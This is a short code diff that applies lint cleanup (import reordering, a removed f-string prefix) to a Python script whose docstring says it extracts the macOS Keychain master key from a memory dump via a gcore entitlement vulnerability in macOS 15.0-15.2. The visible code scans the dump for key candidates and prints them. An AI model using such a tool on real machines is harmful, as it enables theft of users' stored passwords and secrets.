@@ -7,9 +7,10 @@ This script searches for the Keychain master key pattern in a memory dump.
 Works on macOS 15.0-15.2 (Sequoia) with the gcore entitlement vulnerability.
 """
 
-import sys
-import re
 import mmap
+import re
+import sys
+
 
 def find_master_key(core_file):
     """Search for Keychain master key in memory dump"""
@@ -27,7 +28,7 @@ def find_master_key(core_file):
                 if b'SALTED-SHA512-PBKDF2' in candidate:
                     key_hex = candidate.hex()
                     found_keys.append(key_hex)
-                    print(f"Found potential master key:")
+                    print("Found potential master key:")
                     print(f"  Hex: {key_hex}")
                     print(f"  Offset: {match.start()}")
                     print()
